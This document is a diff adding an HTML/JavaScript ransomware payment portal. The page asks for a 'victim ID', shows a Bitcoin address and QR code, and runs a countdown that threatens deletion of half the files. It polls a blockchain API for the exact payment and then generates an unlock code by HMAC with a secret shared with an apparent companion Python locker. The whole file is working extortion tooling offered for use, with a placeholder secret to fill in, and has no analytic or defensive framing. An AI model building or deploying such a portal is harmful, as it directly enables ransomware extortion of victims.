@@ -1,0 +1,300 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<title>FILE RECOVERY PORTAL</title>
+<style>
+:root{--red:#b00000;--dk:#7a0000;--bg:#140000;--ink:#ffd9d9}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:15px/1.6 Consolas,monospace;
+     display:flex;justify-content:center;padding:32px 16px}
+.wrap{width:100%;max-width:620px}
+h1{color:#fff;font-size:24px;letter-spacing:2px;margin:0 0 4px}
+.sub{color:#e8a0a0;font-size:12px;letter-spacing:1px;margin-bottom:22px}
+.card{background:#1e0000;border:1px solid #5a0000;padding:20px;margin-bottom:16px}
+.card.ok{border-color:#0b6b2e;background:#04200e}
+.card.warn{border-color:#b00000;background:#2a0000}
+label{display:block;font-size:12px;color:#ffb0b0;margin-bottom:6px;letter-spacing:1px}
+input{width:100%;background:#3a0000;border:0;color:#fff;font:20px Consolas,monospace;
+      padding:12px;text-align:center;letter-spacing:3px}
+button{background:var(--dk);color:#fff;border:0;font:14px Consolas,monospace;
+       padding:12px 20px;cursor:pointer;letter-spacing:1px}
+button:hover{background:#a00000}
+button.ghost{background:#2a0000}
+button.ghost:hover{background:#4a0000}
+.row{display:flex;gap:10px;flex-wrap:wrap;margin-top:12px}
+.mono{font-size:13px;word-break:break-all;background:#2a0000;padding:10px}
+.big{font-size:22px;color:#fff;letter-spacing:1px}
+.hide{display:none}
+.err{color:#ff8888;font-size:13px;margin-top:8px}
+.muted{color:#c08080;font-size:12px}
+a{color:#ffb0b0}
+.clock{font-size:20px;color:#fff;letter-spacing:2px}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <h1>FILE RECOVERY PORTAL</h1>
+  <div class="sub">SYSTEM RESTORE SERVICE &middot; SESSION-ENCRYPTED</div>
+
+  <div class="card hide warn" id="deadline"></div>
+
+  <div class="card" id="s1">
+    <label>ENTER YOUR VICTIM ID</label>
+    <input id="code" placeholder="WSH-XXXX-NNNN" autocomplete="off" spellcheck="false">
+    <div class="row"><button onclick="lookup()">CONTINUE</button></div>
+    <div class="err hide" id="e1"></div>
+    <div class="muted" style="margin-top:10px">
+      The ID is displayed on the locked screen. Format WSH-XXXX-NNNN.
+    </div>
+  </div>
+
+  <div class="card hide" id="s2">
+    <label>YOUR PAYMENT AMOUNT &mdash; MUST MATCH THE LOCKED SCREEN EXACTLY</label>
+    <input id="satsIn" inputmode="numeric" autocomplete="off" spellcheck="false">
+    <div class="muted" id="usd" style="margin-top:6px"></div>
+    <div class="row">
+      <img id="qr" width="200" height="200" alt="payment qr">
+      <div style="flex:1;min-width:220px">
+        <label>ADDRESS</label>
+        <div class="mono" id="addr"></div>
+        <div class="row">
+          <button class="ghost" onclick="copy('addr')">COPY ADDRESS</button>
+          <button class="ghost" onclick="copy('satsIn')">COPY AMOUNT</button>
+        </div>
+        <div class="muted" style="margin-top:8px">
+          Send the <b>exact</b> amount shown. A rounded figure will not register.
+        </div>
+      </div>
+    </div>
+    <div class="row">
+      <a id="mempool" target="_blank" rel="noopener">view on blockchain</a>
+      <button class="ghost" onclick="recheck()">CHECK NOW</button>
+    </div>
+  </div>
+
+  <div class="card hide" id="s3">
+    <label>STATUS</label>
+    <div id="status" class="muted">waiting for transaction&hellip;</div>
+  </div>
+
+  <div class="card ok hide" id="s4">
+    <label>PAYMENT CONFIRMED</label>
+    <div class="muted">Enter this recovery code on the locked screen to release your files.</div>
+    <div class="big" id="unlock" style="margin-top:10px"></div>
+    <div class="row"><button class="ghost" onclick="copy('unlock')">COPY CODE</button></div>
+  </div>
+</div>
+
+<script>
+/* ---- must match the Python exactly ---- */
+const SECRET  = "CHANGE-THIS-TO-YOUR-OWN-LONG-RANDOM-STRING";
+const ADDRESS = "bc1qjy0xx5zn3sl3jzu9tz00k2xma4fqn2f8e2tedp";
+const BASE_USD = 50;
+const TOL = 2;
+/* --------------------------------------- */
+
+const PRICE_URL = "https://mempool.space/api/v1/prices";
+const API = "https://mempool.space/api/address/" + ADDRESS + "/txs";
+
+let code = "", need = 0, timer = null, done = false, tick = null, deadline = null;
+
+const $ = id => document.getElementById(id);
+const show = id => $(id).classList.remove("hide");
+const hide = id => $(id).classList.add("hide");
+
+function parse(c){
+  const m = /^WSH-([A-Z0-9]{4})-(\d{4})$/.exec(c.trim().toUpperCase());
+  if (!m) return null;
+  return { ident: m[1], off: parseInt(m[2], 10) };
+}
+
+function canonical(p){
+  return "WSH-" + p.ident + "-" + String(p.off).padStart(4, "0");
+}
+
+async function unlockCode(c){
+  const enc = new TextEncoder();
+  const key = await crypto.subtle.importKey(
+    "raw", enc.encode(SECRET), { name: "HMAC", hash: "SHA-256" }, false, ["sign"]);
+  const sig = new Uint8Array(await crypto.subtle.sign("HMAC", key, enc.encode(c)));
+  const hex = [...sig].map(b => b.toString(16).padStart(2, "0")).join("");
+  return hex.slice(0, 6).toUpperCase();
+}
+
+function readHash(){
+  const raw = location.hash.replace(/^#/, "");
+  if (!raw) return {};
+  const parts = raw.split("&");
+  const q = new URLSearchParams(parts.slice(1).join("&"));
+  return { code: parts[0], sat: q.get("s"), d: q.get("d") };
+}
+
+function setDeadline(iso){
+  if (!iso) return;
+  deadline = new Date(iso);
+  if (isNaN(deadline)) { deadline = null; return; }
+  clearInterval(tick);
+  tick = setInterval(renderDeadline, 500);
+  renderDeadline();
+}
+
+function renderDeadline(){
+  if (!deadline) return;
+  const rem = Math.floor((deadline - Date.now()) / 1000);
+  const box = $("deadline");
+  box.classList.remove("hide");
+  if (rem <= 0){
+    box.className = "card warn";
+    box.innerHTML = "<label>TIME EXPIRED</label><div class='muted'>The key window has " +
+      "closed and half of the encrypted files have been deleted. Paying now still " +
+      "releases the remaining files.</div>";
+    clearInterval(tick);
+    return;
+  }
+  box.className = "card";
+  const h = Math.floor(rem / 3600), m = Math.floor(rem % 3600 / 60), s = rem % 60;
+  box.innerHTML = "<label>TIME REMAINING</label><div class='clock'>" +
+    [h, m, s].map(v => String(v).padStart(2, "0")).join(":") + "</div>";
+}
+
+function setAmount(sat){
+  need = sat;
+  $("satsIn").value = sat.toLocaleString();
+  $("addr").textContent = ADDRESS;
+  $("qr").src = "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=" +
+    encodeURIComponent("bitcoin:" + ADDRESS + "?amount=" + (sat / 1e8).toFixed(8));
+  $("mempool").href = "https://mempool.space/address/" + ADDRESS;
+  fetch(PRICE_URL).then(r => r.json()).then(d => {
+    if (d && d.USD) $("usd").textContent = "≈ $" + (sat / 1e8 * d.USD).toFixed(2) + " USD";
+  }).catch(() => {});
+}
+
+async function lookup(){
+  hide("e1");
+  const p = parse($("code").value);
+  if (!p){
+    $("e1").textContent = "Invalid ID. Expected format WSH-XXXX-NNNN.";
+    show("e1");
+    return;
+  }
+  code = canonical(p);
+
+  const h = readHash();
+  if (h.d) setDeadline(h.d);
+
+  hide("s1");
+
+  if (h.sat && /^\d+$/.test(h.sat)){
+    setAmount(parseInt(h.sat, 10));
+  } else {
+    let price;
+    try {
+      const r = await fetch(PRICE_URL);
+      price = (await r.json()).USD;
+    } catch (e){
+      price = null;
+    }
+    if (!price){
+      $("satsIn").value = "";
+      $("satsIn").placeholder = "enter the sats shown on your screen";
+      $("addr").textContent = ADDRESS;
+      $("mempool").href = "https://mempool.space/address/" + ADDRESS;
+      show("s2");
+      $("satsIn").addEventListener("input", onManual);
+      $("status").textContent = "price feed unreachable — type the amount from your locked screen.";
+      show("s3");
+      return;
+    }
+    setAmount(Math.max(1, Math.floor(BASE_USD / price * 1e8) + p.off));
+  }
+
+  show("s2");
+  show("s3");
+  start();
+}
+
+function onManual(){
+  const v = parseInt($("satsIn").value.replace(/[^\d]/g, ""), 10);
+  if (!v) return;
+  need = v;
+  $("qr").src = "https://api.qrserver.com/v1/create-qr-code/?size=200x200&data=" +
+    encodeURIComponent("bitcoin:" + ADDRESS + "?amount=" + (v / 1e8).toFixed(8));
+}
+
+function start(){
+  clearInterval(timer);
+  poll();
+  timer = setInterval(poll, 15000);
+}
+
+function recheck(){
+  const v = parseInt($("satsIn").value.replace(/[^\d]/g, ""), 10);
+  if (v) need = v;
+  poll();
+}
+
+async function poll(){
+  if (done || !need) return;
+  let txs;
+  try {
+    const r = await fetch(API, { cache: "no-store" });
+    txs = await r.json();
+  } catch (e){
+    $("status").textContent = "network unreachable — retrying…";
+    return;
+  }
+  if (!Array.isArray(txs)){
+    $("status").textContent = "address feed unavailable — retrying…";
+    return;
+  }
+  const now = Date.now() / 1000;
+  for (const tx of txs){
+    for (const v of (tx.vout || [])){
+      if (v.scriptpubkey_address !== ADDRESS) continue;
+      if (Math.abs((v.value || 0) - need) > TOL) continue;
+      if (tx.status && tx.status.confirmed){
+        const bt = tx.status.block_time || 0;
+        if (bt && now - bt > 43200) continue;
+        finish(tx.txid);
+        return;
+      }
+      $("status").textContent = "transaction seen in mempool — awaiting 1 confirmation…";
+      return;
+    }
+  }
+  $("status").textContent = "no matching transaction yet — waiting for exactly " +
+    need.toLocaleString() + " sats…";
+}
+
+async function finish(txid){
+  done = true;
+  clearInterval(timer);
+  clearInterval(tick);
+  $("status").textContent = "confirmed in block — txid " + txid.slice(0, 16) + "…";
+  const up = await unlockCode(code);
+  $("unlock").textContent = up.slice(0, 3) + "-" + up.slice(3);
+  hide("s3");
+  show("s4");
+}
+
+function copy(id){
+  const el = $(id);
+  const t = (el.value !== undefined && id === "satsIn")
+    ? String(need)
+    : el.textContent.replace(/,/g, "");
+  navigator.clipboard.writeText(t);
+}
+
+/* auto-open from a script-supplied link */
+(function boot(){
+  const h = readHash();
+  if (h.d) setDeadline(h.d);
+  if (h.code){
+    $("code").value = h.code;
+    lookup();
+  }
+})();
+</script>
+</html>
